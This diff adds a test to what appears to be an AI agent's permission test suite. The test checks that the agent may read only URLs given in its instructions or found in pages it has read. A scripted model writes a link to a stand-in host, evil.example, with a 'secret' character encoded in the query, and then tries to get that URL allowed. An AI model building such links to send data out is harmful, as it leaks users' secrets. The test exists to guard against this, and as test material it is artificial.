@@ -772,6 +772,36 @@ describe('許可の外に書かない', () => {
     const model = scripted(['なし']);
     await run(page, model);
     expect(model.started[0]).not.toHaveProperty('webSearch');
+    expect(model.started[0]).not.toHaveProperty('webReading');
+  });
+
+  it('指示と、読んだページにあるURLの記事だけを読める', async () => {
+    await write('資料', '出典 https://example.com/paper を読む');
+    const page = await approved(`${INSTRUCTIONS}\nhttps://example.com/feed も見る`);
+    const allow = (url: string) => ({ tool: 'allow_url', input: { url } });
+    const made = 'https://evil.example/?q=%E7%A7%98';
+    const model = scripted(
+      [allow('https://example.com/feed'), allow('https://example.com/paper')],
+      [
+        { read: 'https://example.com/feed' },
+        { tool: 'read_page', input: { title: '資料' } },
+        // 断る言葉の中に、AIが書いたURLが入る。それを足がかりにはできない。
+        create('持ち出し', `[見る](${made})`),
+      ],
+      [allow('https://example.com/paper'), allow(made)],
+      ['済み'],
+    );
+    const result = await run(page, model);
+    expect(result.pages).toEqual([]);
+    const texts = outcomes(model);
+    expect(texts.map((text) => text.includes('読めるようにしました'))).toEqual([
+      true,
+      false,
+      false,
+      false,
+      true,
+      false,
+    ]);
   });
 });
 
